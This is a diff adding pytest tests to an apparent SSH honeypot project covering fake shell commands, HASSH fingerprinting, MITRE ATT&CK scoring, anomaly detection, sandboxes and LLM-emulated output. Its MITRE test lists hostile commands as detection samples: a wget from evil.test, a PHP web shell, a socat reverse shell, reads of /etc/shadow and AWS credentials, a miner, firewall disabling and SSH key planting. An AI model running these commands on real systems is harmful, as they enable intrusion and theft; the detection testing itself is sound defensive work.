@@ -2,18 +2,26 @@
 
 from __future__ import annotations
 
+import asyncio
 import importlib
 import json
+import struct
+import sys
+import types
 from pathlib import Path
 
 import pytest
 
 from cowriex import geoip
+from cowriex.anomaly import CommandAnomalyDetector, extract_features
 from cowriex.cli import main as cli_main
 from cowriex.commands import CommandAdapter
+from cowriex.commands.base import commands as cmd_registry
 from cowriex.config import LLMSettings, load_settings
 from cowriex.hassh import HASSHDNA, hassh_action_applies, infer_client_software, is_synthetic_hassh
 from cowriex.mitre import _normalize_homoglyphs, score_command
+from cowriex.sandbox import DockerSandbox, DockerSDKSandbox, FirecrackerSandbox, GVisorSandbox, create_sandbox
+from cowriex.sensor.fingerprint import extract_hassh
 from cowriex.sensor.limits import ConnectionLimiter
 from cowriex.sensor.tty import TTYLogger, detect_fuzz
 from cowriex.vfs import VirtualFileSystem
@@ -43,6 +51,54 @@ def test_command_adapter_core_linux_commands() -> None:
     assert adapter.run("pwd").strip().startswith("/")
     assert adapter.run("ls /etc")
     assert "AKIA" in adapter.run("cat /root/.aws/credentials")
+
+
+def test_all_registered_commands_run_without_errors() -> None:
+    vfs = VirtualFileSystem.for_deception("full", seed_canary_keys=True)
+    assert len(cmd_registry) >= 180
+    for name in sorted(cmd_registry):
+        adapter = CommandAdapter(fs=vfs, hostname="prod-node-01", username="root")
+        output = adapter.run(name)
+        assert isinstance(output, str)
+
+
+def test_registered_commands_with_common_arguments() -> None:
+    vfs = VirtualFileSystem.for_deception("full", seed_canary_keys=True)
+    adapter = CommandAdapter(fs=vfs, hostname="prod-node-01", username="root")
+    samples = {
+        "ls -la /root": "prod_backup_credentials",
+        "cat /etc/passwd": "root:",
+        "head -n 2 /etc/passwd": "root:",
+        "tail -n 2 /etc/os-release": "ID=ubuntu",
+        "wc -l /etc/passwd": "/etc/passwd",
+        "echo -n hello": "hello",
+        "uname -a": "Linux",
+        "hostname": "prod-node-01",
+        "id": "uid=0(root)",
+        "whoami": "root",
+        "df -h": "/dev",
+        "free -m": "Mem",
+        "ps aux": "PID",
+        "netstat -antp": "tcp",
+        "crontab -l": "backup.sh",
+        "iptables -L": "Chain INPUT",
+        "env": "PATH=",
+        "uptime": "load average",
+        "passwd": "password updated",
+        "dig example.com": "ANSWER SECTION",
+        "nslookup example.com": "Address",
+    }
+    for command, expected in samples.items():
+        assert expected in adapter.run(command), command
+
+    assert "No such file" in adapter.run("head -n 2 /no/such/file")
+    assert "No such file" in adapter.run("tail -n 2 /no/such/file")
+    assert "No such file" in adapter.run("wc /no/such/file")
+    adapter.stdin = "alpha\nbeta\ngamma\ndelta\n"
+    assert adapter.run("head -n 2") == "alpha\nbeta\n"
+    assert adapter.run("tail -n 1") == "delta\n"
+    assert adapter.run("wc -l") == "4\n"
+    adapter.stdin = ""
 
 
 def test_hassh_dna_and_client_inference() -> None:
@@ -270,6 +326,272 @@ def test_hassh_synthetic_filter_and_sighting() -> None:
     stats = dna.get_stats("h1")
     assert stats["count"] == 1
     assert dna.get_stats("missing") == {}
+
+
+def _nl(items: list[str]) -> bytes:
+    data = ",".join(items).encode()
+    return struct.pack("!I", len(data)) + data
+
+
+class _FakeConn:
+    def __init__(self, info: dict[str, object] | None = None, kexinit: bytes = b"", kex: object = None) -> None:
+        self._info = info or {}
+        self._client_kexinit = kexinit
+        if kex is not None:
+            self._kex = kex
+
+    def get_extra_info(self, name: str, default: object = None) -> object:
+        return self._info.get(name, default)
+
+
+def test_fingerprint_extract_hassh_paths() -> None:
+    raw = (
+        bytes([20])
+        + b"\x00" * 16
+        + _nl(["curve25519-sha256"])
+        + _nl(["ssh-ed25519"])
+        + _nl(["aes128-ctr"])
+        + _nl(["aes128-ctr"])
+        + _nl(["hmac-sha2-256"])
+        + _nl(["hmac-sha2-256"])
+        + _nl(["none"])
+        + _nl(["none"])
+        + b"\x00" * 5
+    )
+    hassh, algos = extract_hassh(_FakeConn(kexinit=raw))
+    assert hassh and len(hassh) == 32
+    assert algos == "curve25519-sha256;aes128-ctr;hmac-sha2-256;none"
+
+    hassh2, algos2 = extract_hassh(
+        _FakeConn(
+            info={
+                "kex_algs": ["curve25519-sha256"],
+                "enc_algs": "aes128-ctr",
+                "mac_algs": ["hmac-sha2-256"],
+                "cmp_algs": ["none"],
+            }
+        )
+    )
+    assert hassh2 == hassh and algos2 == algos
+
+    hassh3, algos3 = extract_hassh(
+        _FakeConn(
+            info={"recv_cipher": ["aes128-ctr"], "recv_mac": ["hmac-sha2-256"], "recv_compression": ["none"]},
+            kex=types.SimpleNamespace(algorithm="curve25519-sha256"),
+        )
+    )
+    assert hassh3 and algos3 == "curve25519-sha256;aes128-ctr;hmac-sha2-256;none"
+
+    hassh4, algos4 = extract_hassh(
+        _FakeConn(info={"client_version": "SSH-2.0-OpenSSH_9.6", "server_version": "SSH-2.0-OpenSSH_9.6"})
+    )
+    assert hassh4 and algos4 and algos4.startswith("client:SSH-2.0-OpenSSH_9.6;server:")
+    assert is_synthetic_hassh(hassh4, algos4)
+
+
+def test_hassh_dna_database_shape_and_eviction() -> None:
+    dna = HASSHDNA(max_seen=2)
+    assert len(dna._KNOWN) == 33
+    for hassh, entry in dna._KNOWN.items():
+        assert len(hassh) == 32
+        assert {"client_software", "botnet_family", "threat_level"} <= set(entry)
+        assert entry["threat_level"] in {"low", "medium", "high", "critical"}
+    for hassh in ("a", "b", "c"):
+        dna.record_sighting(hassh, "203.0.113.1")
+    assert dna.get_stats("a") == {}
+    assert dna.get_stats("c")["count"] == 1
+
+
+def test_mitre_pattern_coverage() -> None:
+    samples = {
+        "wget http://evil.test/a.sh": "T1105",
+        "bash -c 'id'": "T1059.004",
+        "python3 -c 'print(1)'": "T1059.004",
+        "perl -e 'print 1'": "T1059.004",
+        "chmod 777 /tmp/x": "T1222",
+        "chown root /tmp/x": "T1222",
+        "uname -a": "T1082",
+        "cat /etc/os-release": "T1082",
+        "free -m": "T1082",
+        "whoami": "T1033",
+        "cat /etc/passwd": "T1033",
+        "netstat -antp": "T1046",
+        "cat /etc/shadow": "T1003",
+        "mimikatz": "T1003",
+        "iptables -F": "T1562",
+        "setenforce 0": "T1562",
+        "ssh -p 2222 root@10.0.0.1": "T1021.004",
+        "systemctl enable evil": "T1543.002",
+        "xmrig --donate-level 1": "T1496",
+        "echo '<?php system($_GET[c]); ?>' > /var/www/html/shell.php": "T1505.003",
+        "socat TCP:1.2.3.4:4444 EXEC:sh": "T1090",
+        "powershell.exe -nop": "T1059.001",
+        "cmd /c whoami": "T1059.003",
+        "gpg -c /root/data": "T1486",
+        "cat /root/.aws/credentials": "T1555",
+        "nc -l -p 4444": "T1571",
+        "echo ssh-rsa AAA >> /root/.ssh/authorized_keys": "T1098",
+    }
+    for command, expected in samples.items():
+        assert expected in score_command(command)["mitre_techniques"], command
+
+
+def test_anomaly_training_state_and_corrupt_recovery(tmp_path: Path) -> None:
+    assert len(extract_features("test")) == 16
+    state = tmp_path / "anomaly.json"
+    det = CommandAnomalyDetector(state_path=state, window_size=20)
+    for i in range(12):
+        result = det.score("ls -la" if i % 2 else "uname -a")
+        assert "anomaly_score" in result
+    assert det.stats["total_commands_analyzed"] == 12
+    assert det.stats["model_ready"] is True
+    saved = json.loads(state.read_text(encoding="utf-8"))
+    assert saved["total_commands"] == 10
+
+    det.score("id")
+    det.save()
+    saved = json.loads(state.read_text(encoding="utf-8"))
+    assert saved["total_commands"] == 13
+
+    det2 = CommandAnomalyDetector(state_path=state, window_size=20)
+    assert det2.stats["total_commands_analyzed"] == 13
+    assert det2.stats["model_ready"] is False
+
+    state.write_text("not-json", encoding="utf-8")
+    assert CommandAnomalyDetector(state_path=state, window_size=20).stats["total_commands_analyzed"] == 0
+    state.write_text("[1, 2]", encoding="utf-8")
+    assert CommandAnomalyDetector(state_path=state, window_size=20).stats["total_commands_analyzed"] == 0
+
+
+@pytest.mark.asyncio
+async def test_sandbox_factory_and_runtimes(monkeypatch) -> None:
+    assert isinstance(create_sandbox("docker"), DockerSandbox)
+    assert isinstance(create_sandbox("firecracker"), FirecrackerSandbox)
+    assert isinstance(create_sandbox("gvisor"), (GVisorSandbox, DockerSandbox))
+
+    gv = GVisorSandbox()
+    gv._available = False
+    code, out = await gv.execute("id", "/root")
+    assert code == 1 and "gVisor" in out
+
+    fc = FirecrackerSandbox()
+    fc._available = False
+    code, out = await fc.execute("id", "/root")
+    assert code == 1 and "Firecracker" in out
+    fc._available = True
+    code, out = await fc.execute("id", "/root")
+    assert code == 1 and "VM image" in out
+
+    class _FakeProc:
+        returncode = 0
+
+        async def communicate(self) -> tuple[bytes, bytes]:
+            return (b"uid=0(root)\n", b"")
+
+        def kill(self) -> None:
+            return None
+
+    async def _fake_exec(*args: object, **kwargs: object) -> _FakeProc:
+        return _FakeProc()
+
+    from cowriex import sandbox as sandbox_module
+
+    monkeypatch.setattr(sandbox_module.asyncio, "create_subprocess_exec", _fake_exec)
+    code, out = await DockerSandbox().execute("id", "/root")
+    assert code == 0 and "uid=0(root)" in out
+
+    monkeypatch.setitem(sys.modules, "docker", None)
+    code, out = await DockerSDKSandbox().execute("id", "/root")
+    assert code == 0 and "uid=0(root)" in out
+
+    class _SlowProc(_FakeProc):
+        async def communicate(self) -> tuple[bytes, bytes]:
+            await asyncio.sleep(1.0)
+            return (b"", b"")
+
+    async def _slow_exec(*args: object, **kwargs: object) -> _SlowProc:
+        return _SlowProc()
+
+    monkeypatch.setattr(sandbox_module.asyncio, "create_subprocess_exec", _slow_exec)
+    slow = DockerSandbox()
+    slow.timeout = 0.05
+    code, out = await slow.execute("sleep 5", "/root")
+    assert code == 124 and "timeout" in out.lower()
+
+
+@pytest.mark.asyncio
+async def test_vfs_agent_gemini_and_litellm_paths(monkeypatch) -> None:
+    ctx = VFSContext(hostname="prod-node-01", os_version="Ubuntu 24.04.1 LTS")
+
+    class _FakeResp:
+        def __init__(self, data: dict[str, object]) -> None:
+            self._data = data
+
+        def raise_for_status(self) -> None:
+            return None
+
+        def json(self) -> dict[str, object]:
+            return self._data
+
+    class _FakeClient:
+        def __init__(self, data: dict[str, object]) -> None:
+            self.calls: list[tuple[str, dict[str, object]]] = []
+            self._data = data
+
+        async def post(self, url: str, **kwargs: object) -> _FakeResp:
+            self.calls.append((url, kwargs))
+            return _FakeResp(self._data)
+
+        async def aclose(self) -> None:
+            return None
+
+    gemini_agent = VFSAgent(
+        LLMSettings(provider="gemini", model="gemini-1.5-flash", api_key="gem-key", enable_sandbox=False),
+        ctx,
+    )
+    await gemini_agent._client.aclose()
+    fake_client = _FakeClient({"candidates": [{"content": {"parts": [{"text": "gem-output"}]}}]})
+    gemini_agent._client = fake_client
+    output, mode = await gemini_agent.run_command_with_mode("mysterytool --flag")
+    assert output == "gem-output" and mode == "llm"
+    _url, kwargs = fake_client.calls[0]
+    assert kwargs["params"] == {"key": "gem-key"}
+    assert "mysterytool" in kwargs["json"]["contents"][0]["parts"][0]["text"]
+    await gemini_agent.close()
+
+    calls: dict[str, object] = {}
+
+    class _Msg:
+        content = "lite-output"
+
+    class _Choice:
+        message = _Msg()
+
+    class _LiteResp:
+        choices = [_Choice()]
+
+    async def _acompletion(**kwargs: object) -> _LiteResp:
+        calls.update(kwargs)
+        return _LiteResp()
+
+    fake_litellm = types.ModuleType("litellm")
+    fake_litellm.acompletion = _acompletion
+    monkeypatch.setitem(sys.modules, "litellm", fake_litellm)
+    lite_agent = VFSAgent(
+        LLMSettings(
+            provider="litellm",
+            model="openai/gpt-4o-mini",
+            api_key="k",
+            endpoint="https://opencode.ai/inference/go/openai/v1",
+            enable_sandbox=False,
+        ),
+        ctx,
+    )
+    output2, mode2 = await lite_agent.run_command_with_mode("mysterytool --flag")
+    assert output2 == "lite-output" and mode2 == "llm"
+    assert calls["extra_body"] == {"reasoning_effort": "none"}
+    assert "x-opencode-session" in calls["extra_headers"]
+    await lite_agent.close()
 
 
 @pytest.mark.asyncio
